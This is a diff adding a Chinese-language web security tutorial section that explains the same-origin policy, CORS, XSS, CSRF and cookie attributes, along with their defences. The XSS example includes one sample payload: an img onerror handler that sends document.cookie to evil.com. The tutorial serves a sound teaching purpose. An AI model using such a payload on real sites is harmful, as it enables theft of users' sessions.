@@ -1,0 +1,156 @@
+<h3>9.1 同源策略</h3>
+<p><strong>同源 = 协议 + 域名 + 端口完全相同</strong>。</p>
+<table>
+<thead>
+<tr>
+<th>页面 A</th>
+<th>页面 B</th>
+<th>是否同源</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>https://a.com</code></td>
+<td><code>https://a.com/list</code></td>
+<td>是</td>
+</tr>
+<tr>
+<td><code>https://a.com</code></td>
+<td><code>http://a.com</code></td>
+<td>否（协议）</td>
+</tr>
+<tr>
+<td><code>https://a.com</code></td>
+<td><code>https://www.a.com</code></td>
+<td>否（域名）</td>
+</tr>
+<tr>
+<td><code>https://a.com:443</code></td>
+<td><code>https://a.com:8080</code></td>
+<td>否（端口）</td>
+</tr>
+</tbody>
+</table>
+<p>同源策略限制三件事：</p>
+<ol>
+<li>不能读另一个源的 Cookie、localStorage。</li>
+<li>不能读另一个源的 DOM。</li>
+<li>不能随意发跨源请求（AJAX 受 CORS 限制）。</li>
+</ol>
+<p><strong>注意</strong>：<code>&lt;img&gt;</code>、<code>&lt;script&gt;</code>、<code>&lt;link&gt;</code> 可以跨源加载，但你不能读它们的内容。</p>
+<h3>9.2 CORS</h3>
+<p>跨源请求时，浏览器会自动加 <code>Origin</code> 头，服务器决定是否允许：</p>
+<pre><code class="language-http">Origin: https://a.com
+</code></pre>
+<pre><code class="language-http">Access-Control-Allow-Origin: https://a.com
+Access-Control-Allow-Methods: GET, POST
+Access-Control-Allow-Headers: Content-Type
+Access-Control-Allow-Credentials: true
+</code></pre>
+<p><strong>简单请求 vs 预检请求</strong>：</p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>条件</th>
+<th>行为</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>简单请求</td>
+<td>GET/HEAD/POST + 少量 Content-Type</td>
+<td>直接发</td>
+</tr>
+<tr>
+<td>预检请求</td>
+<td>PUT/DELETE、自定义头、JSON</td>
+<td>先发 OPTIONS 问</td>
+</tr>
+</tbody>
+</table>
+<p>带 Cookie 的跨域请求：</p>
+<pre><code class="language-js">fetch(url, { credentials: 'include' })
+</code></pre>
+<p>服务器必须返回 <code>Access-Control-Allow-Credentials: true</code>，且 <code>Allow-Origin</code> 不能是 <code>*</code>。</p>
+<p><strong>常见报错</strong>：</p>
+<pre><code class="language-text">Access to fetch at '...' from origin '...' has been blocked by CORS policy
+</code></pre>
+<p>排查顺序：服务器有没有配 CORS → 预检有没有通过 → 是否带 Cookie 但 Allow-Origin 是 <code>*</code>。</p>
+<h3>9.3 XSS</h3>
+<p><strong>跨站脚本</strong>：攻击者把可执行脚本注入页面，在别的用户浏览器里运行。</p>
+<p>三种类型：</p>
+<table>
+<thead>
+<tr>
+<th>类型</th>
+<th>注入位置</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>存储型</td>
+<td>数据库（评论、昵称）</td>
+</tr>
+<tr>
+<td>反射型</td>
+<td>URL 参数</td>
+</tr>
+<tr>
+<td>DOM 型</td>
+<td>前端代码直接写 <code>innerHTML</code></td>
+</tr>
+</tbody>
+</table>
+<p><strong>攻击示例</strong>：</p>
+<pre><code class="language-js">// 危险：直接渲染用户输入
+box.innerHTML = userInput
+// 输入 &lt;img src=x onerror="fetch('https://evil.com?c='+document.cookie)"&gt;
+</code></pre>
+<p><strong>防御</strong>：</p>
+<ol>
+<li>输出编码：用 <code>textContent</code>，或对 <code>&lt;</code>、<code>&gt;</code>、<code>&amp;</code>、<code>"</code> 转义。</li>
+<li>富文本用白名单过滤（如 DOMPurify）。</li>
+<li>Cookie 加 <code>HttpOnly</code>，JS 读不到。</li>
+<li>CSP（内容安全策略）：</li>
+</ol>
+<pre><code class="language-http">Content-Security-Policy: default-src 'self'; script-src 'self'
+</code></pre>
+<p>CSP 能禁止内联脚本和外部恶意脚本，是最后一道防线。</p>
+<h3>9.4 CSRF</h3>
+<p><strong>跨站请求伪造</strong>：用户已登录 A 站，攻击者诱导他访问 B 站，B 站偷偷向 A 站发请求，浏览器自动带上 A 的 Cookie。</p>
+<p><strong>防御</strong>：</p>
+<ol>
+<li><code>SameSite=Lax/Strict</code>：跨站请求不自动带 Cookie。</li>
+<li>CSRF Token：请求里带一个攻击者猜不到的 token。</li>
+<li>校验 <code>Origin</code> / <code>Referer</code>。</li>
+<li>敏感操作二次确认。</li>
+</ol>
+<h3>9.5 隐私边界</h3>
+<table>
+<thead>
+<tr>
+<th>属性</th>
+<th>作用</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>Secure</code></td>
+<td>只走 HTTPS</td>
+</tr>
+<tr>
+<td><code>HttpOnly</code></td>
+<td>JS 不可读</td>
+</tr>
+<tr>
+<td><code>SameSite</code></td>
+<td>限制跨站携带</td>
+</tr>
+<tr>
+<td>权限 API</td>
+<td>定位、摄像头、剪贴板需用户授权</td>
+</tr>
+</tbody>
+</table>
+<p><strong>原则</strong>：能不收集就不收集，能不长期存就不长期存，敏感数据加密存。</p>
